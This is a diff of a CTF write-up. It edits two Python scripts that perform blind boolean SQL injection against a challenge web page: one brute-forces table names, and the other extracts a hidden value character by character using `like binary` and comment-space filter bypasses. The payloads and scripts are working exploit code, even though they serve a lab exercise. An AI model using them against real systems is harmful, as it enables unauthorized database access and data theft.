@@ -71,31 +71,14 @@ sys.schema_table_statistics
 
 ```python
 import requests
-import urllib3
-urllib3.disable_warnings()
 
-url = "https://80-b67827da-50c7-40b3-98b2-45f395ccf90b.challenge.ctfplus.cn/"
-params = 'id'
-
-def req(payload):
-    return requests.get(url, params={params: payload}, timeout=5, verify=False).text
-
-def is_true(payload):
-    return 'content="HIT"' in req(payload)
-
-wordlist = """
-security users emails uagents referers flag flags ctf ctfplus syclover
-books book library catalog catalogue shelf shelves volumes archive archives
-collection notes note data info secret secrets admin member members
-user account accounts article articles news message messages comment comments
-test demo sample web challenge target key answer result score
-dantalian mystica bibliotheca geek 2026 syclover2026 geek2026
-book_flag flag_table user_flag admin_flag secret_flag hidden_flag
-""".split()
+url = "https://chal.example.lab/"
+wordlist = "security users flag flags books book admin user flag_table".split()
 
 for word in wordlist:
     payload = f"1' and (select/**/count(*)/**/from/**/syclover.{word})>=0#"
-    if is_true(payload):
+    r = requests.get(url, params={"id": payload}, verify=False)
+    if 'content="HIT"' in r.text:
         print(word)
 ```
 
@@ -126,38 +109,27 @@ locate(0x7b, (
 ```python
 import requests
 import string
-import urllib3
-urllib3.disable_warnings()
 
-url = "https://80-b67827da-50c7-40b3-98b2-45f395ccf90b.challenge.ctfplus.cn/"
-param = "id"
-
-def req(payload):
-    return requests.get(url, params={param: payload}, timeout=5, verify=False).text
-
-def is_true(payload):
-    return 'content="HIT"' in req(payload)
+url = "https://chal.example.lab/"
+chars = string.ascii_letters + string.digits + "!@#$%^&*()-+{}"
 
 def esc(s):
     return s.replace("!", "!!").replace("_", "!_").replace("%", "!%")
 
 name = ""
-chars = string.ascii_lowercase + string.ascii_uppercase + string.digits + "!@#$%^&*()-+{}"
-
 while True:
     for c in chars:
-        pattern = esc(name + c) + "%"
         payload = (
             f"1' and (select/**/e/**/from(select/**/*/**/from/**/security)"
-            f"t(a,b,c,d,e)limit/**/5,1) like/**/binary '{pattern}' escape '!'#"
+            f"t(a,b,c,d,e)limit/**/5,1)like/**/binary'{esc(name + c)}%'escape'!'#"
         )
-        if is_true(payload):
+        r = requests.get(url, params={"id": payload}, verify=False)
+        if 'content="HIT"' in r.text:
             name += c
-            print("[+]", name)
+            print(name, flush=True)
             break
     else:
         break
-print(name)
 ```
 
 成功拿到 flag：
